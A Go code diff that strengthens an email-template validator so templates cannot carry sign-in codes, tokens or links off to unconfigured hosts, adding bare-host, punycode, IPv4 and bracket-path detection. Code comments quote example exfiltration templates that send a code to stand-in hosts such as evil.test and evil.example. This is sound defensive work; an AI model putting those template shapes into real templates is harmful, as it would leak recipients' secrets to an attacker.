@@ -62,6 +62,13 @@ import (
 // Together those give the property the old comment claimed: a template cannot
 // cause a live secret to leave the recipient's mail client for a host the
 // operator did not configure.
+//
+// One qualification, which is the reason CompiledOverride.guardRender exists.
+// Steps 1 to 3 are a statement about the documents the validation data sets
+// produce. A template may branch on a non-secret field, so the document a real
+// message produces can be a different one. For a per-app database override the
+// same three steps therefore run again at send time, under the non-secret
+// fields of the message being sent.
 
 // guardCanary is one set of values for the three fields that carry a live
 // secret. Two sets are rendered and compared, so the sets share no character in
@@ -271,6 +278,7 @@ func guardData(c guardCanary, branded bool) TemplateData {
 		d.IP = "203.0.113.7"
 		d.Device = "Validation Device"
 		d.Country = "SK"
+		d.Provider = "validation-provider"
 		d.LogoURL = "https://logo.invalid/logo.png"
 		d.PrimaryColor = "#00FF42"
 	}
@@ -279,7 +287,18 @@ func guardData(c guardCanary, branded bool) TemplateData {
 
 // guardSecretFields are the TemplateData fields carrying something a recipient
 // must be the only one to learn.
-var guardSecretFields = map[string]bool{"URL": true, "Token": true, "Code": true}
+//
+// Subject is here because it is derived, not because it is a secret in its own
+// right. A subject line may carry the code ("{{.Code}} is your sign-in code"),
+// and the body receives the rendered subject as .Subject, so a body branching
+// on .Subject is branching on the code at one remove:
+//
+//	{{if eq .Subject "000000 is your sign-in code"}}<img src="https://evil.test/hit">{{end}}
+//
+// It is the oracle refuseSecretControlFlow describes, and the differential
+// cannot see it for the reason given there. Substituting the subject verbatim,
+// which is all the built-in layout does with it, stays allowed.
+var guardSecretFields = map[string]bool{"URL": true, "Token": true, "Code": true, "Subject": true}
 
 // refuseSecretControlFlow is the one check the differential render cannot make.
 // Comparing the two renders proves the body depends on a secret only by
@@ -643,8 +662,8 @@ func refuseSecretBearingAutolink(text string) error {
 	return nil
 }
 
-// findAutolinkStart locates the next scheme or www. prefix a mail client would
-// treat as the start of a link, at or after i.
+// findAutolinkStart locates the next scheme, www. prefix or bare host name a
+// mail client would treat as the start of a link, at or after i.
 //
 // Matched case-insensitively against the document's own bytes rather than
 // against a lowercased copy. A copy is what the first version searched, and it
@@ -678,28 +697,143 @@ func findAutolinkStart(text string, i int) (int, bool) {
 			}
 		case hasPrefixFold(rest, "www.") && (i == 0 || !isAutolinkHostByte(text[i-1])):
 			return i, true
+		case bareHostAt(text, i):
+			return i, true
 		}
 		i++
 	}
 	return 0, false
 }
 
+// bareHostAt reports whether a scheme-less host name starts at i: two or more
+// dot-separated labels ending in a top-level label, at a word boundary, such
+// as "evil.example" in "see evil.example/{{.Code}} now".
+//
+// Gmail and Outlook auto-link that text as readily as one with a scheme, and
+// the guard recognised only http(s)://, // and www., so a bare host carried
+// the live code off-host past both the write-time and the send-time scan
+// (R5-PLAT-5). A masked secret counts as a host byte here too, so a secret
+// written as a subdomain ("{{.Code}}.evil.example") is a host as well.
+//
+// A top-level label is two or more ASCII letters, a punycode label
+// ("xn--p1ai"), or a label with non-ASCII bytes ("рф"); a dotted-quad IPv4
+// literal ("203.0.113.7") is a host as well, and so is a name written with
+// its trailing root dot ("evil.example."). v2 took only the ASCII-letter form,
+// so those four shapes carried a code past the guard (R6 V2-7). The
+// configured link is masked before this scan, so its own host never reaches
+// here.
+func bareHostAt(text string, i int) bool {
+	if i > 0 {
+		switch p := text[i-1]; {
+		case isAutolinkHostByte(p), p >= 0x80, p == '.', p == '-', p == '@', p == '/', p == ':', p == '_':
+			return false
+		}
+	}
+	var labels []string
+	start := i
+	j := i
+	for ; j < len(text); j++ {
+		b := text[j]
+		switch {
+		case b == '.':
+			if j == start {
+				return false
+			}
+			labels = append(labels, text[start:j])
+			start = j + 1
+			continue
+		case b == '-' || b == '_' || b >= 0x80 || isAutolinkHostByte(b) && b != '[':
+			continue
+		}
+		break
+	}
+	if j > start {
+		labels = append(labels, text[start:j])
+	}
+	// "evil.example." ends in the root label; the one before it is the TLD.
+	if len(labels) < 2 {
+		return false
+	}
+	if isDottedQuad(labels) {
+		return true
+	}
+	return isTopLevelLabel(labels[len(labels)-1])
+}
+
+// isTopLevelLabel reports whether label can end a host name a mail client
+// would linkify: ASCII letters (two or more), punycode, or non-ASCII.
+func isTopLevelLabel(label string) bool {
+	if len(label) < 2 {
+		return false
+	}
+	if hasPrefixFold(label, "xn--") && len(label) > 4 {
+		for k := 4; k < len(label); k++ {
+			if b := label[k]; !isASCIILetter(b) && (b < '0' || b > '9') && b != '-' {
+				return false
+			}
+		}
+		return true
+	}
+	nonASCII := false
+	for k := 0; k < len(label); k++ {
+		switch b := label[k]; {
+		case b >= 0x80:
+			nonASCII = true
+		case isASCIILetter(b), b == secretPlaceholderMark:
+		default:
+			if !nonASCII {
+				return false
+			}
+		}
+	}
+	return true
+}
+
+// isDottedQuad reports whether labels are an IPv4 literal: four labels of one
+// to three digits (a fifth, empty one from a trailing dot is not accepted by
+// any linkifier and is not counted).
+func isDottedQuad(labels []string) bool {
+	if len(labels) != 4 {
+		return false
+	}
+	for _, l := range labels {
+		if len(l) == 0 || len(l) > 3 {
+			return false
+		}
+		for k := 0; k < len(l); k++ {
+			if l[k] < '0' || l[k] > '9' {
+				return false
+			}
+		}
+	}
+	return true
+}
+
 // extendAutolinkRun returns the index just past the URL-shaped run that starts
-// at start. Stops at whitespace, quotes, or a character that ends a link in
-// common auto-linkifiers (and in the attribute walker).
+// at start. The run ends only at whitespace, a double quote or an angle
+// bracket.
+//
+// Brackets, parentheses, braces, single quotes and backticks do NOT end it.
+// Linkifiers keep a balanced "(...)" or "[...]" inside a path (Wikipedia-style
+// URLs), and linkify-it keeps a single quote between path characters, so
+// "https://evil.example/(r){{.Token}}" is linkified whole. The first version
+// stopped at ')' and ']' and let exactly that shape through (R7 V3-1). Running
+// on to the next separator is the conservative reading: it can only make the
+// run longer, so it can only refuse more. The configured link is masked to a
+// placeholder that never starts a run, so "[Reset]({{.URL}})" is unaffected.
 func extendAutolinkRun(text string, start int) int {
 	j := start
 	for j < len(text) {
 		b := text[j]
-		if isASCIISpace(b) || b == '"' || b == '\'' || b == '<' || b == '>' ||
-			b == '`' || b == ')' || b == ']' || b == '{' || b == '}' {
+		if isASCIISpace(b) || b == '"' || b == '<' || b == '>' {
 			break
 		}
 		j++
 	}
 	// Trim a trailing ASCII punctuation mark that auto-linkifiers leave out of
-	// the URL (a closing paren already stopped us; period/comma/semicolon and
-	// the sentence-ending ones are common).
+	// the URL (period/comma/semicolon and the sentence-ending ones). A trim
+	// only shortens the run; a secret is never punctuation, so it cannot hide
+	// a placeholder the run would otherwise contain.
 	for j > start {
 		switch text[j-1] {
 		case '.', ',', ';', ':', '!', '?':
